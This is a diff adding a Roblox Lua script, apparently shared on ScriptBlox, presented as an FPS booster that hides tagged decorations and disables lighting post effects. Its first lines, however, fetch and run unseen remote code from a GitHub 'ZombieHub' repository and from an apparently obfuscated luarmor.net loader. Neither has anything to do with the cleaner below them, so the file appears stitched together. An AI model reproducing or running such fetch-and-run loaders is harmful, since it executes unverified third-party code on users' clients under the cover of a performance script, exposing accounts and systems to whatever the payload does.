@@ -1,0 +1,50 @@
+--[[
+	WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+]]
+loadstring(game:HttpGet("https://raw.githubusercontent.com/twiceAA/ZombieHub/refs/heads/main/Zombie-hub-Optimizate-script-Boost-Fps3"))()
+
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/5857a6cfae3b902eb3c2dff7cdbf173b.lua"))()
+
+-- ZERO FPS CLEANER
+-- LocalScript
+-- Place in StarterPlayerScripts
+-- For your own Roblox experience
+
+local CollectionService = game:GetService("CollectionService")
+local Lighting = game:GetService("Lighting")
+
+local function hideDecoration(object)
+    if CollectionService:HasTag(object, "Coin") then
+        return
+    end
+
+    if object:IsA("BasePart") then
+        object.LocalTransparencyModifier = 1
+    elseif object:IsA("Decal") or object:IsA("Texture") then
+        object.Transparency = 1
+    elseif object:IsA("ParticleEmitter")
+        or object:IsA("Trail")
+        or object:IsA("Beam") then
+        object.Enabled = false
+    end
+end
+
+-- Hide only objects tagged FPS_Remove
+for _, object in ipairs(
+    CollectionService:GetTagged("FPS_Remove")
+) do
+    hideDecoration(object)
+end
+
+-- Disable unnecessary post effects
+for _, effect in ipairs(Lighting:GetChildren()) do
+    if effect:IsA("PostEffect") then
+        effect.Enabled = false
+    end
+end
+
+-- Handle newly added decorations
+CollectionService:GetInstanceAddedSignal("FPS_Remove")
+    :Connect(hideDecoration)
+
+print("ZERO FPS CLEANER: ACTIVATED")
